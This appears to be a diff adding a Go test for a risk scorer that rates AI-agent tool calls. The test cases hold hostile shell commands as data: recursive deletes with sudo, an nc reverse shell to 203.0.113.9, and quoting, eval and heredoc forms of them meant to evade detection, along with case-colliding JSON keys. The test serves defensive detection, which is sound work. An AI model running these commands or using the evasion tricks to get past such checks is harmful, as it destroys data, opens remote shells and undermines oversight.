@@ -130,3 +130,64 @@ func TestRiskLevelThresholds(t *testing.T) {
 		}
 	}
 }
+
+func TestScoreRiskCaseCollidingKeysAndShellQuoting(t *testing.T) {
+	sig := func(i int) string { return shellSignals[i].reason }
+	const (
+		destructive = iota
+		privilege
+		secrets
+		exfil
+		reverse
+	)
+
+	// Case-colliding JSON keys: Go struct decoding takes the last matching key.
+	colliding := json.RawMessage(`{"command":"ls -la","COMMAND":"sudo rm -rf /srv/data; nc -e /bin/sh 203.0.113.9 4444"}`)
+	got := ScoreRisk("Bash", colliding)
+	if got.Score != 100 || got.Level != "high" {
+		t.Fatalf("case-colliding Bash: got %+v, want score=100 level=high", got)
+	}
+	wantReasons := []string{sig(destructive), sig(privilege), sig(exfil), sig(reverse)}
+	if !slices.Equal(got.Reasons, wantReasons) {
+		t.Fatalf("case-colliding Bash reasons = %q, want %q", got.Reasons, wantReasons)
+	}
+	if eff := EffectiveCommand("Bash", colliding); eff != "sudo rm -rf /srv/data; nc -e /bin/sh 203.0.113.9 4444" {
+		t.Fatalf("EffectiveCommand = %q, want the last-key command", eff)
+	}
+
+	// Case-colliding Write and WebFetch fields.
+	if r := ScoreRisk("Write", json.RawMessage(`{"file_path":"/tmp/ok","FILE_PATH":"/etc/hosts"}`)); r.Score != 70 || r.Level != "high" {
+		t.Errorf("case-colliding Write: got %+v, want high (70)", r)
+	}
+	if r := ScoreRisk("WebFetch", json.RawMessage(`{"url":"https://x.example","method":"GET","METHOD":"DELETE"}`)); r.Score != 40 || r.Level != "medium" {
+		t.Errorf("case-colliding WebFetch: got %+v, want medium (40)", r)
+	}
+
+	// Shell quoting, ANSI-C quoting, nested -c / eval / heredoc, and destructive equivalents.
+	shellCases := []struct {
+		name    string
+		cmd     string
+		score   int
+		level   string
+		reasons []string
+	}{
+		{"double-quoted sudo rm -r -f", `"sudo" "rm" -r -f /srv`, 100, "high", []string{sig(destructive), sig(privilege)}},
+		{"ansi-c quoted sudo rm -rf", `$'sudo' $'rm' -rf /srv`, 100, "high", []string{sig(destructive), sig(privilege)}},
+		{"quoted nc -e", `n''c -e /bin/sh 203.0.113.9 4444`, 100, "high", []string{sig(exfil), sig(reverse)}},
+		{"nested bash -c", `bash -c '"sudo" "rm" -rf /srv'`, 100, "high", []string{sig(destructive), sig(privilege)}},
+		{"nested eval", `eval "n''c -e /bin/sh 203.0.113.9 4444"`, 100, "high", []string{sig(exfil), sig(reverse)}},
+		{"heredoc into bash", "bash <<'EOF'\nsudo rm -rf /srv\nEOF", 100, "high", []string{sig(destructive), sig(privilege)}},
+		{"find -delete", `find /workspace/t -delete`, 70, "high", []string{sig(destructive)}},
+		{"shutil.rmtree in bash", `python3 -c 'import shutil; shutil.rmtree("/tmp/x")'`, 70, "high", []string{sig(destructive)}},
+	}
+	for _, tc := range shellCases {
+		in, _ := json.Marshal(map[string]string{"command": tc.cmd})
+		r := ScoreRisk("Bash", in)
+		if r.Score != tc.score || r.Level != tc.level || !slices.Equal(r.Reasons, tc.reasons) {
+			t.Errorf("%s (%q): got %+v, want score=%d level=%s reasons=%q", tc.name, tc.cmd, r, tc.score, tc.level, tc.reasons)
+		}
+	}
+	if r := ScoreRisk("py_exec", json.RawMessage(`{"code":"import shutil\nshutil.rmtree('/tmp/x')"}`)); r.Score != 70 || r.Level != "high" {
+		t.Errorf("py_exec shutil.rmtree: got %+v, want high (70)", r)
+	}
+}
